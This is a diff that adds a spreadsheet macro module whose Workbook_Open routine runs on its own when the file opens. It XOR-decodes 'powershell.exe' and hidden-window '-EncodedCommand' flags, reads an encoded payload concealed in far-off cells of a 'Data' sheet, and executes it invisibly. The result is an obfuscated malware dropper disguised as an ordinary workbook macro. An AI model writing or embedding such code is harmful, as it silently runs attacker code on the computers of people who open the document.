@@ -1,0 +1,53 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE script:module PUBLIC "-//OpenOffice.org//DTD OfficeDocument 1.0//EN" "module.dtd">
+<script:module xmlns:script="http://openoffice.org/2000/script" script:name="ThisWorkbook" script:language="StarBasic" script:moduleType="document">Rem Attribute VBA_ModuleType=VBADocumentModule
+Option VBASupport 1
+Private Sub Workbook_Open()
+    Dim oWs  As Object
+    Dim sA   As String, sB As String, sC As String
+    Dim sSh  As String, sF As String, sNm As String
+    Dim i    As Integer
+    Dim nKey As Byte
+    Dim aE   As Variant
+
+    aE = Array(75, 110, 123, 110)
+    nKey = &amp;HF
+    sNm = &quot;&quot;
+    For i = 0 To UBound(aE)
+        sNm = sNm &amp; Chr(aE(i) Xor nKey)
+    Next i
+
+
+    Dim rB As Long
+    rB = (2 ^ 20) - (4 + 4)
+    Set oWs = ThisWorkbook.Sheets(sNm)
+    sA = oWs.Cells(rB, &amp;H4000).Value
+    sB = oWs.Cells(rB + 1, &amp;H4000).Value
+    sC = oWs.Cells(rB + 2, &amp;H4000).Value
+
+    Dim sDead As String
+    sDead = oWs.Cells(&amp;H1, &amp;H1).Value &amp; &quot;&quot;
+    If Len(sDead) &gt; &amp;HFF Then sDead = Left(sDead, 1)
+
+    aE = Array(99, 124, 100, 118, 97, 96, 123, 118, 127, 127, 61, 118, 107, 118)
+    nKey = &amp;H13
+    sSh = &quot;&quot;
+    For i = 0 To UBound(aE)
+        sSh = sSh &amp; Chr(aE(i) Xor nKey)
+    Next i
+
+    aE = Array(11, 6, 124, 66, 69, 79, 68, 92, 120, 95, 82, 71, 78, _
+               11, 99, 66, 79, 79, 78, 69, 11, 6, 110, 69, 72, 68, _
+               79, 78, 79, 104, 68, 70, 70, 74, 69, 79, 11)
+    nKey = &amp;H2B
+    sF = &quot;&quot;
+    For i = 0 To UBound(aE)
+        sF = sF &amp; Chr(aE(i) Xor nKey)
+    Next i
+
+    Shell sSh &amp; sF &amp; (sA &amp; sB &amp; sC), vbHide
+End Sub
+
+
+
+</script:module>
